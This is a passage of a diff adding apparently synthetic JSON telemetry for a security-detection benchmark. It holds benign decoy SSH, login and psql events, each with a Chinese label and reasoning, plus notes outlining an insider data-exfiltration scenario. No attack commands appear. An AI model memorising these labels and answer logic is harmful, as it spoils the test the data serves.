+        "host": "db",
+        "t": 52286,
+        "step": null,
+        "ta": [],
+        "user": "report.export",
+        "reason": "既有业务归档程序经gpg加密后交付同SaaS企业租户，作为真实敏感读取和大流量对照。",
+        "pid": 24600,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "process",
+        "host": "ws2",
+        "t": 52200,
+        "step": null,
+        "ta": [],
+        "pid": 10220,
+        "ppid": 6800,
+        "image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe",
+        "parent": "C:\\Program Files\\Ops\\jobrunner.exe",
+        "cmd": "ssh.exe report.export@@DB_IP@ psql -h 127.0.0.1 -d finance -c 'select count(*) from reporting.summary'",
+        "user": "ops.platform",
+        "sources": [
+          "ecar",
+          "sysmon",
+          "security"
+        ],
+        "reason": "另一Windows主机同PID同账号的既定摘要查询，不能跨主机误关联。"
+      },
+      {
+        "kind": "network",
+        "host": "ws2",
+        "t": 52201,
+        "step": null,
+        "ta": [],
+        "pid": 10220,
+        "dst": "@DB_IP@",
+        "port": 22,
+        "image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe",
+        "sources": [
+          "ecar",
+          "sysmon",
+          "zeek"
+        ],
+        "user": "ops.platform",
+        "service": "ssh",
+        "reason": "相同目标端口的独立合法会话。"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 52202,
+        "step": null,
+        "ta": [],
+        "pid": 24691,
+        "user": "report.export",
+        "src": "@WS2_IP@",
+        "logon_id": "ssh-24691",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "与攻击同秒同账号但源主机不同的会话。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 52203,
+        "step": null,
+        "ta": [],
+        "pid": 24701,
+        "ppid": 24691,
+        "image": "/usr/bin/psql",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "psql -h 127.0.0.1 -d finance -c 'select count(*) from reporting.summary'",
+        "user": "report.export",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "合法会话只访问既定reporting摘要，不按账号整窗收录。"
+      }
+    ],
+    "notes": [
+      "攻击从已存在的jobrunner及OpenSSH开始，没有Office父进程或新二进制；无需以稀有可执行文件定位。",
+      "report.export按场景已有数据库读取权限，滥用授权范围，不假设临时授予root或数据库超级用户。",
+      "标签依事先定义的业务作业范围与租户政策；Windows既有jobrunner参数为reporting.summary/corporate，攻击子会话却导出private表并送personal。正常公开发布也可合法送personal，不能把该字符串写成恶意规则。",
+      "公私租户只是此场业务事实，下一场不应把personal字符串固化为通用恶意规则。",
+      "同秒同账号的合法SSH来自另一工作站；物理记录边界按源主机、目标登录pid和进程实例确定。"
+    ]
+  }
+]
